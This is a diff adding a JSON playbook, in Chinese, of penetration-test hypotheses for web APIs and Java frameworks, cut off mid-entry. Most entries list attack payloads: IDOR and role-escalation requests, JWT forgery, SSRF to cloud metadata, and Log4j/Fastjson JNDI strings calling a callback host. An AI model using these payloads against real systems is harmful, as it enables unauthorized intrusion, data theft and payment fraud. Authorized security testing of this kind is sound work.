@@ -1,0 +1,1115 @@
+[
+  {
+    "id": "web.idor-bola",
+    "domain": "web-api",
+    "title": "对象引用越权（IDOR/BOLA）",
+    "lenses": ["authz"],
+    "match": ["/api/", "id=", "user_id", "uid=", "order_id", "account", "uuid", "profile", "member", "object", "file_id", "invoice"],
+    "stages": ["assess", "vuln-scan", "exploit"],
+    "vuln_class": "idor",
+    "mutation_family": "idor",
+    "exploitability": 90,
+    "impact": "high",
+    "cost": "low",
+    "noise": "low",
+    "statement": "接口 {{ENDPOINT}} 只按客户端提供的对象标识取数而未校验归属：把当前账号的对象 ID 换成另一合法 ID 时能读到或改到他人对象",
+    "entry": "{{ENDPOINT}}（携带已登录低权账号的 Cookie 或 Authorization）",
+    "precondition": "已有一个可正常访问的普通账号和一处带对象 ID 的接口",
+    "test_steps": [
+      "用普通账号访问 {{ENDPOINT}} 并记录响应结构、状态码与当前对象 ID 作为基线",
+      "保持同一身份，把 ID 改成相邻值或从 /me、列表、导出、JS 中收集到的他人合法 ID",
+      "对读、写、删除分别验证：GET 他人对象、PATCH 改他人字段、DELETE 删他人对象",
+      "用无 Cookie 的匿名请求重复一次以区分未授权访问与越权；只取证明所需的最小字段"
+    ],
+    "payloads": [
+      "GET {{ENDPOINT}}?id={{ID}} HTTP/1.1",
+      "GET {{ENDPOINT}}?id={{ID_NEXT}}",
+      "PATCH {{ENDPOINT}}/{{ID_OTHER}} HTTP/1.1  body: {\"role\":\"admin\"}",
+      "POST {{ENDPOINT}}/batch  body: {\"ids\":[{{ID_OTHER}}]}"
+    ],
+    "expected_evidence": "他人对象真实字段（脱敏后）与基线响应差异、200/204 或修改后回读；记录两账号 ID 与原始请求响应",
+    "failure_signal": "所有相邻或他人 ID 均返回 403/404 或与基线完全相同的当前用户对象；先改测 JSON body、批量接口、GraphQL alias 等传参位置",
+    "alternative": "测 BOLA 的批量或嵌套变体：POST body 顶层 id、对象数组、GraphQL node(id:)、导出接口、前端隐藏的组件数据",
+    "kill_criteria": "连续 3 种传参位置（query/body/path）用 10 个合法 ID 仍全部 403/404 且无对象存在性差异，置 refuted，转 BOPLA 或功能越权",
+    "references": [
+      {"title": "OWASP API Security API1:2023 BOLA", "url": "https://owasp.org/API-Security/editions/2023/en/0xa1-broken-object-level-authorization/"},
+      {"title": "PortSwigger IDOR", "url": "https://portswigger.net/web-security/access-control/idor"}
+    ]
+  },
+  {
+    "id": "web.jwt-weak",
+    "domain": "web-api",
+    "title": "JWT 校验缺陷（弱密钥/算法/声明篡改）",
+    "lenses": ["auth", "crypto"],
+    "match": ["jwt", "eyj", "bearer", "authorization", "jwk", "kid", "token"],
+    "stages": ["assess", "vuln-scan", "exploit"],
+    "vuln_class": "auth-jwt",
+    "mutation_family": "auth-jwt",
+    "exploitability": 70,
+    "impact": "high",
+    "cost": "low",
+    "noise": "low",
+    "statement": "站点用 JWT 表达身份但服务端只解码不严格验签：弱 HMAC 密钥、alg 混淆或 kid/jku 注入可让低权 token 变成管理员",
+    "entry": "Authorization: Bearer {{JWT}} 或 Cookie 中的 token",
+    "precondition": "已捕获至少一个有效 JWT，并能观察解码后的 header/payload",
+    "test_steps": [
+      "Base64URL 解码 {{JWT}} 的 header 与 payload，记录 alg、sub、role、exp、kid、jku 等声明",
+      "在授权测试范围内先只改 payload 的非特权声明（如 username/uid）重放，确认服务端是否重新验签",
+      "换 alg 为 none 或 HS/RS 混淆（用公钥当 HMAC 密钥）重放；只对本地或授权目标验证",
+      "若存在 kid/jku，测路径穿越 dict:// 或指向自控 JWKS 的注入；弱密钥用离线字典在本地校验"
+    ],
+    "payloads": [
+      "{\"alg\":\"none\",\"typ\":\"JWT\"}",
+      "{\"alg\":\"HS256\",\"kid\":\"../../../../dev/null\"}",
+      "{\"alg\":\"RS256\",\"jku\":\"https://{{CALLBACK_HOST}}/jwks.json\"}",
+      "翻转 payload 中 role 为 admin 并保留原签名",
+      "修改 sub 为 {{TARGET_USER_ID}} 并保留原签名"
+    ],
+    "expected_evidence": "篡改后的 token 被后台接口接受（200 且返回管理员数据或成功写入）的完整请求与响应；或离线破解出的弱密钥",
+    "failure_signal": "服务端对任何篡改都返回 401 signature invalid，且 alg=none/kid 注入被拒绝；转查 refresh token 不轮换、登出后 token 仍有效、或 cookie 作用域问题",
+    "alternative": "测刷新与登出语义：旧 refresh token 复用、密码修改后旧会话不失效、token 在 URL/日志/Referer 中泄露",
+    "kill_criteria": "已确认强随机签名且 alg 固定、刷新后旧 token 全部失效，置 refuted，转会话固定或 OAuth redirect_uri 检查",
+    "references": [
+      {"title": "PortSwigger JWT attacks", "url": "https://portswigger.net/web-security/jwt"},
+      {"title": "OWASP WSTG Testing JSON Web Tokens", "url": "https://owasp.org/www-project-web-security-testing-guide/"}
+    ]
+  },
+  {
+    "id": "web.func-authz",
+    "domain": "web-api",
+    "title": "功能级越权与隐藏管理接口",
+    "lenses": ["authz"],
+    "match": ["admin", "manage", "role", "permission", "menu", "export", "dashboard", "console", "internal", "/api/"],
+    "stages": ["recon", "assess", "vuln-scan"],
+    "vuln_class": "broken-access-control",
+    "mutation_family": "idor",
+    "exploitability": 70,
+    "impact": "high",
+    "cost": "medium",
+    "noise": "medium",
+    "statement": "前端按角色隐藏的管理接口在后端未做功能级鉴权：普通用户 token 或匿名请求直接访问 /admin、/export、/manage 类端点返回数据或执行成功",
+    "entry": "JS bundle、路由表、swagger、菜单接口中暴露的 {{ENDPOINT}}",
+    "precondition": "已拿到一个普通账号，或目标允许匿名访问部分业务面",
+    "test_steps": [
+      "从 JS chunk、sourcemap、swagger、路径字典提炼管理/导出/内部端点并去重",
+      "用普通用户 token 请求该端点，记录状态码与响应；再不带 token 请求一次",
+      "若返回 403，尝试换方法（GET→POST/PUT）、加尾斜杠、大小写、/v1 与 /internal 前缀、以及 X-Original-URL 等头",
+      "对导出/批量接口只用最小样本验证越权读取，不批量拖库"
+    ],
+    "payloads": [
+      "GET /admin/{{ENDPOINT}}  (普通用户 token)",
+      "GET /api/internal/{{ENDPOINT}}  (无 token)",
+      "POST /api/users/{{UID}}/role  body: {\"role\":\"admin\"}",
+      "GET /api/export?limit=5  (普通用户 token)"
+    ],
+    "expected_evidence": "普通用户请求管理端点返回 200 且包含非本人或管理配置数据；或身份被提升后回读成功",
+    "failure_signal": "所有隐藏端点对普通用户均 403 或重定向登录 → 转 IDOR/BOPLA，检查菜单接口是否下发超集权限",
+    "alternative": "优先测返回 JSON 的导出、统计、审批、用户列表接口，以及前端已隐藏但后端仍挂载的旧版本路由 /v0 /v1 /old",
+    "kill_criteria": "JS 与路由中无可达管理端点或全部强制鉴权，置 refuted，转业务逻辑类假设",
+    "references": [
+      {"title": "PortSwigger Access control", "url": "https://portswigger.net/web-security/access-control"},
+      {"title": "OWASP WSTG Testing for Privilege Escalation", "url": "https://owasp.org/www-project-web-security-testing-guide/"}
+    ]
+  },
+  {
+    "id": "web.mass-assignment",
+    "domain": "web-api",
+    "title": "批量赋值与属性级越权（BOPLA）",
+    "lenses": ["authz", "business-logic"],
+    "match": ["profile", "update", "settings", "register", "role", "is_admin", "balance", "vip", "user", "account"],
+    "stages": ["vuln-scan", "exploit"],
+    "vuln_class": "mass-assignment",
+    "mutation_family": "idor",
+    "exploitability": 70,
+    "impact": "high",
+    "cost": "low",
+    "noise": "medium",
+    "statement": "更新个人资料/注册接口直接把请求 JSON 合并到用户对象：提交角色、余额、权限、审批状态等未展示字段会被服务端接受",
+    "entry": "PUT/PATCH {{ENDPOINT}}（个人资料、设置、下单、注册等）",
+    "precondition": "有一个可正常修改自身资料的账号，且已知响应/对象字段名",
+    "test_steps": [
+      "先只改一个无害字段（昵称）确认接口与返回结构，记录回读方式",
+      "在 JSON 顶层追加 role、is_admin、type、status、balance、credits、department 等字段分别测试，避免一次混合过多字段",
+      "用 GET /me、列表接口或重新登录后的菜单验证字段是否持久生效",
+      "若顶层被过滤，试嵌套包装（user:{}、data:{}、fields:[]）与 HTTP PATCH 的 JSON Patch 语法"
+    ],
+    "payloads": [
+      "PATCH {{ENDPOINT}} {\"nickname\":\"test1\",\"role\":\"admin\"}",
+      "PATCH {{ENDPOINT}} {\"is_admin\":true}",
+      "POST /api/register {\"username\":\"{{USER}}\",\"password\":\"{{PASS}}\",\"role\":\"admin\"}",
+      "PUT {{ENDPOINT}} {\"user\":{\"id\":{{UID}},\"balance\":999999}}"
+    ],
+    "expected_evidence": "回读接口显示 role=admin 或余额/权限字段被改，且重新登录后仍生效（避免只是本地缓存）",
+    "failure_signal": "只回显修改后的 nickname，其它字段被忽略，或返回 422 列出非法字段；转 JWT 声明篡改或间接权限接口",
+    "alternative": "寻找二次写入口：批量导入、邀请码注册、第三方绑定回调、管理员代改接口，它们常绕过同一白名单",
+    "kill_criteria": "至少 3 类敏感字段在 2 种包装方式下均被忽略且回读不变，置 refuted，转越权或业务逻辑",
+    "references": [
+      {"title": "OWASP API Security API3:2023 BOPLA", "url": "https://owasp.org/API-Security/editions/2023/en/0xa3-broken-object-property-level-authorization/"},
+      {"title": "PortSwigger Mass assignment", "url": "https://portswigger.net/web-security/access-control"}
+    ]
+  },
+  {
+    "id": "web.race-condition",
+    "domain": "web-api",
+    "title": "竞态条件与单包并发",
+    "lenses": ["business-logic", "race"],
+    "match": ["redeem", "coupon", "withdraw", "transfer", "pay", "quota", "limit", "verify", "sms", "stock", "points"],
+    "stages": ["vuln-scan", "exploit"],
+    "vuln_class": "race-condition",
+    "mutation_family": "idor",
+    "exploitability": 50,
+    "impact": "high",
+    "cost": "medium",
+    "noise": "high",
+    "statement": "优惠券/提现/积分/库存接口的检查与扣减之间存在竞态窗口：并发提交同一资源会突破次数或余额限制",
+    "entry": "POST {{ENDPOINT}}（领取、兑换、提现、转账、库存扣减）",
+    "precondition": "有一个可用于测试的普通账号和至少一次成功的合法基线请求",
+    "test_steps": [
+      "正常提交一次记录精确请求体、Header 与响应，确认业务限制与错误文案",
+      "准备同一请求的 N 份（先 N=10，逐步提升），让多连接同时发出；条件允许时用 HTTP/2 单包并发或最后一字节同步",
+      "对比结果：成功次数是否超过 1、余额/库存是否变为不合理值；操作后立刻查订单、余额与审计接口",
+      "只做最小化验证并保留可复现的时间线，不刷爆业务数值"
+    ],
+    "payloads": [
+      "并发 10x POST {{ENDPOINT}} 同一 coupon_id",
+      "HTTP/2 多 stream 同帧发送 POST {{ENDPOINT}}",
+      "先占库存再并发支付回调重放",
+      "并发领取 + 立即退款组合"
+    ],
+    "expected_evidence": "同一 resource 多次成功（订单号/积分流水多于 1 条）、余额或库存出现超限，并附带并发请求时间线与回读",
+    "failure_signal": "10 并发全被串行拒绝且流水只有一条 → 转幂等键/重放（旧 token、旧回调、重复订单），或条件竞争以外的 TOCTOU",
+    "alternative": "测幂等与状态机：同一支付回调重放、退款后订单仍可用、取消后旧凭证仍能领取",
+    "kill_criteria": "50 并发与 HTTP/2 单包均只成功一次、流水唯一且无状态回退，置 refuted",
+    "references": [
+      {"title": "PortSwigger Race conditions", "url": "https://portswigger.net/web-security/race-conditions"},
+      {"title": "OWASP WSTG Business logic testing", "url": "https://owasp.org/www-project-web-security-testing-guide/"}
+    ]
+  },
+  {
+    "id": "web.payment-tamper",
+    "domain": "web-api",
+    "title": "支付/订单金额篡改与回调伪造",
+    "lenses": ["business-logic"],
+    "match": ["pay", "order", "amount", "price", "coupon", "recharge", "withdraw", "balance", "checkout", "callback", "notify"],
+    "stages": ["vuln-scan", "exploit"],
+    "vuln_class": "business-logic",
+    "mutation_family": "idor",
+    "exploitability": 50,
+    "impact": "critical",
+    "cost": "medium",
+    "noise": "high",
+    "statement": "支付金额或订单状态由客户端决定，服务端未与订单库核对：改金额/数量/币种或伪造支付回调可零元下单或虚增余额",
+    "entry": "创建订单与支付回调 {{ENDPOINT}}",
+    "precondition": "有沙箱或测试商品/测试账号；仅在明确授权范围内验证",
+    "test_steps": [
+      "正常下单记录服务端返回的订单号与应付金额，以及前端提交的 amount/price/quantity 字段",
+      "对测试订单改 amount=0.01、quantity=-1 或高精度小数、改 currency、把总价与单价分离提交，观察创建结果与支付页金额",
+      "如存在支付回调，测试重复通知、未签名/弱签名通知、改订单号关联（用本人另一订单的回调体）",
+      "只验证测试订单的状态是否被标记为已支付，不实际侵占真实资金"
+    ],
+    "payloads": [
+      "POST {{ENDPOINT}} {\"product_id\":\"{{PID}}\",\"amount\":0.01}",
+      "POST {{ENDPOINT}} {\"quantity\":-1}",
+      "POST /notify {\"order_id\":\"{{OID}}\",\"status\":\"paid\"}",
+      "重放已成功的支付回调 2 次"
+    ],
+    "expected_evidence": "测试订单以 0.01 进入已支付/待发货，或重放回调使余额/订单状态多次变更，附前后回读",
+    "failure_signal": "服务端按订单库重算金额并拒绝修改，回调验签严格；转测优惠券叠加上限、退款逻辑或积分兑换比例",
+    "alternative": "转向退款与优惠券组合：部分退款后全额权益、满减券与折扣码叠加、试用期重复领取",
+    "kill_criteria": "3 类金额篡改与 2 次回调重放均被服务端校验拒绝且无状态变化，置 refuted",
+    "references": [
+      {"title": "OWASP WSTG Business logic testing", "url": "https://owasp.org/www-project-web-security-testing-guide/"},
+      {"title": "PortSwigger Business logic vulnerabilities", "url": "https://portswigger.net/web-security/logic-flaws"}
+    ]
+  },
+  {
+    "id": "web.auth-flow",
+    "domain": "web-api",
+    "title": "验证码/注册/找回密码流程绕过",
+    "lenses": ["auth", "business-logic"],
+    "match": ["captcha", "sms", "verify", "otp", "register", "forgot", "reset", "login", "code", "email"],
+    "stages": ["vuln-scan", "exploit"],
+    "vuln_class": "auth-flow",
+    "mutation_family": "waf-bypass",
+    "exploitability": 50,
+    "impact": "high",
+    "cost": "low",
+    "noise": "medium",
+    "statement": "验证码/重置密码流程只在前端校验或可预测：验证码回显、可复用、无绑定、或通过响应包/时间差爆破拿到有效码",
+    "entry": "发送验证码、校验验证码、找回密码、注册 {{ENDPOINT}}",
+    "precondition": "有可用于测试的手机号/邮箱（自有）与正常流程基线",
+    "test_steps": [
+      "正常走一遍记录请求、响应字段与 cookie；检查返回体中是否直接包含 code 或 debug 字段",
+      "对同一验证码重复提交 2 次、在密码重置与注册流程交叉复用、改手机号参数但保留已收到验证码",
+      "删除 code/空值/数组形式/字符串 'undefined' 提交，观察是否跳过校验",
+      "若存在频率限制，测换 IP/换 header/加空格大小写等轻量绕过，不进行大规模撞库"
+    ],
+    "payloads": [
+      "POST /verify {\"phone\":\"{{PHONE}}\",\"code\":\"0000\"}",
+      "重复提交已成功过的 code 再次重置",
+      "POST /reset {\"phone\":\"{{OTHER_PHONE}}\",\"code\":\"{{VALID_CODE}}\"}",
+      "删除 code 字段 / code:[\"{{VALID_CODE}}\"] / code:\"undefined\""
+    ],
+    "expected_evidence": "对非本人手机号使用同一验证码成功，或验证码重复使用改变密码/绑定；附请求响应与时间线",
+    "failure_signal": "验证码一次性、绑定会话与手机号、失败锁定正常 → 转登录处的账号枚举（不同响应/时间）或默认口令",
+    "alternative": "测响应时间差与错误文案枚举有效账号，再配合弱口令/默认口令作单次验证（不喷洒）",
+    "kill_criteria": "多次复用/跨流程/空值/数组均被拒绝且 5 分钟内同一目标锁定，置 refuted",
+    "references": [
+      {"title": "OWASP WSTG Testing for Authentication", "url": "https://owasp.org/www-project-web-security-testing-guide/"},
+      {"title": "PortSwigger Authentication vulnerabilities", "url": "https://portswigger.net/web-security/authentication"}
+    ]
+  },
+  {
+    "id": "web.graphql",
+    "domain": "web-api",
+    "title": "GraphQL 内省、批量与嵌套越权",
+    "lenses": ["authz", "config-exposure"],
+    "match": ["graphql", "/graphiql", "query", "mutation", "__schema", "gql"],
+    "stages": ["recon", "assess", "vuln-scan"],
+    "vuln_class": "graphql",
+    "mutation_family": "idor",
+    "exploitability": 70,
+    "impact": "medium",
+    "cost": "low",
+    "noise": "low",
+    "statement": "GraphQL 端点开放内省或字段级鉴权遗漏：低权用户可通过 node/id 字段、alias 批量或嵌套查询读取他人数据与隐藏 mutation",
+    "entry": "{{ENDPOINT}}（POST JSON {\"query\":\"...\"}）",
+    "precondition": "已定位 /graphql 或 /graphiql 端点与一个有效会话",
+    "test_steps": [
+      "发送简化内省查询列出 Query/Mutation 字段与参数，观察是否被禁用但别名仍可用",
+      "对返回的 user/order/export 类字段用低权 token 遍历 id/node 参数",
+      "使用 alias 在同一请求里并发多个 id，测速率限制与字段级鉴权是否只在顶层",
+      "检查 __typename、__schema 是否泄露隐藏 mutation 或管理字段"
+    ],
+    "payloads": [
+      "{__schema{queryType{name} mutationType{name}}}",
+      "{user(id:1){id email role} o:order(id:2){id amount}}",
+      "query{node(id:\"{{GID}}\"){... on User{email phone}}}",
+      "mutation{updateUser(id:1,role:ADMIN){ok}}"
+    ],
+    "expected_evidence": "内省返回字段清单，或低权 token 通过 alias/node 读到他人数据、调用管理 mutation 成功的响应",
+    "failure_signal": "内省被禁用且字段级鉴权正常 → 测别名嵌套深度/复杂度 DoS 风险（只做低放大验证）与 batched query 绕过",
+    "alternative": "尝试 GET 查询、Content-Type 变体、批量数组 [{query:..},{query:..}] 绕过前置速率限制",
+    "kill_criteria": "内省、别名遍历、node 枚举均被统一鉴权拦截且无字段差异，置 refuted",
+    "references": [
+      {"title": "PortSwigger GraphQL API vulnerabilities", "url": "https://portswigger.net/web-security/graphql"},
+      {"title": "OWASP API Security API1:2023 BOLA", "url": "https://owasp.org/API-Security/editions/2023/en/0xa1-broken-object-level-authorization/"}
+    ]
+  },
+  {
+    "id": "web.ssrf-metadata",
+    "domain": "web-api",
+    "title": "SSRF 与云元数据/内网服务",
+    "lenses": ["ssrf", "cloud"],
+    "match": ["url=", "callback", "webhook", "image", "fetch", "import", "proxy", "preview", "redirect", "http://", "https://"],
+    "stages": ["vuln-scan", "exploit"],
+    "vuln_class": "ssrf",
+    "mutation_family": "ssrf",
+    "exploitability": 70,
+    "impact": "high",
+    "cost": "low",
+    "noise": "medium",
+    "statement": "服务端抓取用户提供的 URL 时未限制目标：可访问内网 HTTP 服务、云元数据或通过重定向/DNS 绕过白名单",
+    "entry": "接受 URL 的参数或功能 {{ENDPOINT}}（图片加载、预览、webhook、导入、代理）",
+    "precondition": "有一处服务端会主动发起请求的功能，以及可接收回连的自控主机或合作方服务",
+    "test_steps": [
+      "把参数改为 http://{{CALLBACK_HOST}}/ssrf-{{RANDOM}}，在自控监听端确认请求是否到达（记录源 IP）",
+      "若白名单挡外网，试 127.0.0.1、localhost、十进制/十六进制 IP、IPv6 映射、以及指向内网的重定向",
+      "命中内网后只探测少量高价值元数据/管理端口：云 metadata 端点、Redis/Etcd/Consul、内部管理页",
+      "带外验证用 DNS/HTTP 回连，回显只取证明所需片段，不遍历内网大段"
+    ],
+    "payloads": [
+      "url=http://{{CALLBACK_HOST}}/ssrf",
+      "url=http://169.254.169.254/latest/meta-data/",
+      "url=http://[::ffff:127.0.0.1]:8080/",
+      "url=http://{{CALLBACK_HOST}}/r -> 302 Location: http://169.254.169.254/",
+      "url=file:///etc/hostname"
+    ],
+    "expected_evidence": "自控监听端收到请求（含源地址与 UA）或响应回显内网服务内容/元数据临时凭据；保存完整请求响应",
+    "failure_signal": "仅外网自控地址可达但内网被拒，或参数被抓取端直接忽略 → 转测重定向链、DNS rebinding 或 gopher/dict/file 等协议",
+    "alternative": "测盲 SSRF 时间差与 0.0.0.0、[::]、进制 IP、URL 解析差异（@、%23、反斜杠）绕过黑名单",
+    "kill_criteria": "回连地址都未收到请求，且 3 类内网目标与重定向/DNS 绕过均无时间差或回显，置 refuted",
+    "references": [
+      {"title": "PortSwigger SSRF", "url": "https://portswigger.net/web-security/ssrf"},
+      {"title": "CWE-918 SSRF", "url": "https://cwe.mitre.org/data/definitions/918.html"}
+    ]
+  },
+  {
+    "id": "fw.spring-actuator",
+    "domain": "framework-cve",
+    "title": "Spring Boot Actuator 暴露与信息链路",
+    "lenses": ["config-exposure", "framework"],
+    "match": ["spring", "actuator", "jolokia", "gateway", "eureka", "hystrix", "whitelabel", "error", "java"],
+    "stages": ["recon", "assess", "vuln-scan"],
+    "vuln_class": "config-exposure",
+    "mutation_family": "waf-bypass",
+    "exploitability": 90,
+    "impact": "high",
+    "cost": "low",
+    "noise": "low",
+    "statement": "目标暴露 Spring Boot Actuator/Jolokia 等管理端点：env、heapdump、configprops、gateway 路由或信息泄露可导致凭据泄露、RCE 或内网访问",
+    "entry": "/actuator、/actuator/env、/actuator/heapdump、/jolokia、/actuator/gateway/routes",
+    "precondition": "指纹识别到 Spring Boot 或页面出现 Whitelabel Error/JSESSIONID 等 Java 特征",
+    "test_steps": [
+      "依次 GET /actuator、/actuator/health、/actuator/env、/actuator/configprops、/actuator/mappings、/actuator/heapdump 观察暴露面",
+      "检查 env/configprops 中的数据库、Redis、云 AK/SK、JWT secret；heapdump 用本地 strings/内存分析工具提取凭据（只保留最小证据）",
+      "若存在 gateway/hikari 等端点，结合公开 CVE 核对版本与利用条件（先版本指纹，不盲打）",
+      "把拿到的凭据逐一标记来源，未实测登录的不算账号权限"
+    ],
+    "payloads": [
+      "GET /actuator HTTP/1.1",
+      "GET /actuator/env HTTP/1.1",
+      "GET /actuator/heapdump -o heap.bin",
+      "GET /actuator/gateway/routes",
+      "GET /actuator/configprops"
+    ],
+    "expected_evidence": "端点返回 200 且包含 env 属性、配置、路由或堆转储；凭据需有来源引用与后续实测结果",
+    "failure_signal": "全部 404/401 或只暴露 health → 回查上下文路径 /api/actuator、旧版本 /env /heapdump、以及管理端口独立端口的可能",
+    "alternative": "测 /jolokia/exec 与 /actuator/loggers 等写操作；检查 Spring Cloud Gateway CVE 版本条件",
+    "kill_criteria": "所有常见 Actuator 路径及上下文变体均 404/401/仅 health，且版本不匹配已知 CVE，置 refuted",
+    "references": [
+      {"title": "Spring Boot Actuator endpoints", "url": "https://docs.spring.io/spring-boot/reference/actuator/endpoints.html"},
+      {"title": "OWASP WSTG Configuration and Deployment Management Testing", "url": "https://owasp.org/www-project-web-security-testing-guide/"}
+    ]
+  },
+  {
+    "id": "fw.nginx-path",
+    "domain": "framework-cve",
+    "title": "Nginx/反向代理路径解析与缓存走私",
+    "lenses": ["framework", "proxy"],
+    "match": ["nginx", "openresty", "proxy", "gateway", "cdn", "x-accel", "alias", "location", "rewrite"],
+    "stages": ["assess", "vuln-scan"],
+    "vuln_class": "path-parsing",
+    "mutation_family": "waf-bypass",
+    "exploitability": 50,
+    "impact": "high",
+    "cost": "medium",
+    "noise": "low",
+    "statement": "Nginx 的 location/alias 或前后端 URL 解析不一致可绕过鉴权或缓存键：/admin 被 403 但 /admin/..%2f、//admin、/admin.json 等变体命中不同处理路径",
+    "entry": "受保护路径 {{ENDPOINT}} 前的 Nginx/网关/缓存层",
+    "precondition": "已有一个被 403/401/302 保护的路径和明确的前后端代理指纹",
+    "test_steps": [
+      "记录受保护路径的基线响应（403/302/401）与响应头（Server、X-Cache、Via）",
+      "测试路径归一化变体：//、/.、/..;/、%2f、%252f、尾斜杠、分号、大小写、静态后缀",
+      "若存在缓存，比较带/不带 X-Forwarded-Host、X-Original-URL、X-Rewrite-URL 的响应差异",
+      "观察是否落到后端真实处理（200 业务体/重定向到登录），不要对生产缓存做投毒放大"
+    ],
+    "payloads": [
+      "GET //{{ENDPOINT}} HTTP/1.1",
+      "GET /{{ENDPOINT}}/..%2f..%2fadmin",
+      "GET /{{ENDPOINT}}/.;/admin",
+      "GET /{{ENDPOINT}}.json",
+      "X-Original-URL: /admin"
+    ],
+    "expected_evidence": "403/302 变体返回受保护内容的 200 业务响应或命中后端管理接口；记录各变体的状态码/长度/响应体差异",
+    "failure_signal": "所有编码变体均返回同一 403/400 且响应指纹一致 → 转测 HTTP 请求走私（CL/TE）或缓存键问题，需确认前端连接复用",
+    "alternative": "检查 Nginx 内部重定向、X-Accel-Redirect 头、以及静态目录 alias 的路径穿越；读取公开配置错误公告核对版本",
+    "kill_criteria": "路径归一化与常见 header 变体全部被统一拒绝，且无可控转发行为，置 refuted",
+    "references": [
+      {"title": "CWE-444 Inconsistent Interpretation of HTTP Requests", "url": "https://cwe.mitre.org/data/definitions/444.html"},
+      {"title": "PortSwigger HTTP request smuggling", "url": "https://portswigger.net/web-security/request-smuggling"}
+    ]
+  },
+  {
+    "id": "fw.shiro-deser",
+    "domain": "framework-cve",
+    "title": "Shiro rememberMe 反序列化与默认密钥",
+    "lenses": ["deserialization", "framework"],
+    "match": ["shiro", "rememberme", "delete-me", "urldecode", "spring", "java", "cookie"],
+    "stages": ["recon", "vuln-scan", "exploit"],
+    "vuln_class": "deserialization",
+    "mutation_family": "waf-bypass",
+    "exploitability": 70,
+    "impact": "critical",
+    "cost": "medium",
+    "noise": "medium",
+    "statement": "站点使用 Apache Shiro 且 rememberMe 使用默认/弱 AES 密钥：构造加密的 rememberMe Cookie 可触发 Java 反序列化，进而命令执行或回显",
+    "entry": "Cookie: rememberMe={{CIPHERTEXT}}（目标返回 Set-Cookie: rememberMe=deleteMe 表示 Shiro）",
+    "precondition": "响应中出现 rememberMe=deleteMe 或已知使用 Shiro；有授权测试环境和回连主机",
+    "test_steps": [
+      "确认指纹：发送任意 rememberMe 值，观察响应是否 Set-Cookie: rememberMe=deleteMe；记录版本线索",
+      "先做无害探测：用默认密钥尝试加密一个仅触发回连的探测序列化链，确认目标能解密并触发",
+      "核对 Shiro 版本与可利用链依赖（ CommonsBeanutils、CommonsCollections 等），选择与 JDK 匹配的链",
+      "只有确认回连后才升级为命令执行验证；保留最小回显证据"
+    ],
+    "payloads": [
+      "Cookie: rememberMe=1 (观察 deleteMe)",
+      "rememberMe=<AES-CBC(default-key, 探测链)>",
+      "rememberMe=<URL 编码的加密序列化数据>"
+    ],
+    "expected_evidence": "自控回连端收到 DNS/HTTP 请求，或命令回显/写入验证文件成功；附 Cookie 构造参数与版本证据",
+    "failure_signal": "始终 deleteMe 且无回连 → 密钥已更换或链不匹配；转 Shiro 路径绕过（/admin 加 ;.js 等）或会话逻辑缺陷",
+    "alternative": "测 Shiro 权限绕过 CVE：分号、尾斜杠、%2e 等路径变体访问 /admin、或匿名访问 actuator",
+    "kill_criteria": "默认密钥探测无回连且版本不在已知漏洞范围、路径绕过也无效，置 refuted",
+    "references": [
+      {"title": "Apache Shiro security advisories", "url": "https://shiro.apache.org/security.html"},
+      {"title": "CWE-502 Deserialization of Untrusted Data", "url": "https://cwe.mitre.org/data/definitions/502.html"}
+    ]
+  },
+  {
+    "id": "fw.fastjson-jndi",
+    "domain": "framework-cve",
+    "title": "Fastjson/Jackson/Log4j 反序列化与 JNDI 注入",
+    "lenses": ["deserialization", "framework"],
+    "match": ["fastjson", "jackson", "log4j", "log4j2", "spring", "json", "jndi", "ldap", "rmi", "java"],
+    "stages": ["vuln-scan", "exploit"],
+    "vuln_class": "deserialization",
+    "mutation_family": "waf-bypass",
+    "exploitability": 50,
+    "impact": "critical",
+    "cost": "medium",
+    "noise": "medium",
+    "statement": "Java 服务使用存在漏洞的 Fastjson/Jackson（开启多态）或 Log4j2：可控 JSON/日志字段可触发 autotype/JNDI 回连，进而导致 RCE",
+    "entry": "接受 JSON 的业务接口 {{ENDPOINT}} 或会被写入日志的 Header/参数",
+    "precondition": "已识别 Java/JSON 技术栈，具备自控回连端与授权测试条件",
+    "test_steps": [
+      "确认 JSON 解析器与版本线索：错误消息、依赖泄露、/actuator/env、响应头；先做无危害的 DNS/HTTP 回连探测",
+      "Fastjson 可试 @type 探测（java.net.Inet4Address 等 DNS 回连），Jackson 关注 default typing 报错；Log4j 用 ${jndi:ldap://...} 放 Header/参数",
+      "仅在确认回连后，结合目标 JDK 与依赖选择对应利用方式；避免破坏性命令，保留最小回显",
+      "如果无回连，记录失败指纹并转其它攻击面，不盲试大量 payload"
+    ],
+    "payloads": [
+      "{\"@type\":\"java.net.Inet4Address\",\"val\":\"{{CALLBACK_HOST}}\"}",
+      "{\"@type\":\"com.sun.rowset.JdbcRowSetImpl\",\"dataSourceName\":\"ldap://{{CALLBACK_HOST}}/x\",\"autoCommit\":true}",
+      "X-Api-Version: ${jndi:ldap://{{CALLBACK_HOST}}/x}",
+      "User-Agent: ${${lower:j}ndi:ldap://{{CALLBACK_HOST}}/x}"
+    ],
+    "expected_evidence": "自控 LDAP/HTTP/DNS 端收到目标回连，含目标出口 IP 与时间戳；成功利用需回显或文件验证",
+    "failure_signal": "所有回连探针无任何协议流量 → 版本已修补或出网被限；转 SSRF/Actuator 泄露或带外 DNS 的其它入口",
+    "alternative": "测 Jackson 多态、XStream、Hessian、Dubbo 等 Java 反序列化入口；查依赖版本后再决定",
+    "kill_criteria": "已确认组件版本无对应漏洞、3 个回连入口均无流量，置 refuted",
+    "references": [
+      {"title": "CWE-502 Deserialization of Untrusted Data", "url": "https://cwe.mitre.org/data/definitions/502.html"},
+      {"title": "OWASP WSTG Testing for Deserialization", "url": "https://owasp.org/www-project-web-security-testing-guide/"}
+    ]
+  },
+  {
+    "id": "fw.upload-parser",
+    "domain": "framework-cve",
+    "title": "文件上传解析与扩展名绕过",
+    "lenses": ["upload", "framework"],
+    "match": ["upload", "multipart", "file", "avatar", "attachment", "image", "import", "php", "jsp", "aspx"],
+    "stages": ["vuln-scan", "exploit"],
+    "vuln_class": "upload",
+    "mutation_family": "upload",
+    "exploitability": 70,
+    "impact": "high",
+    "cost": "low",
+    "noise": "medium",
+    "statement": "上传接口只按扩展名或 Content-Type 拦截，但服务器仍会解析图片马/双扩展名/服务端脚本或配置文件：上传后可通过可访问路径执行或覆盖配置",
+    "entry": "POST {{ENDPOINT}}（multipart/form-data 文件字段 {{PARAM}}）",
+    "precondition": "已有一个可用上传入口（头像、附件、导入、图片），并知道上传后 URL 的返回格式",
+    "test_steps": [
+      "先上传一个无害 PNG，记录响应中的存储路径/URL 与可访问性",
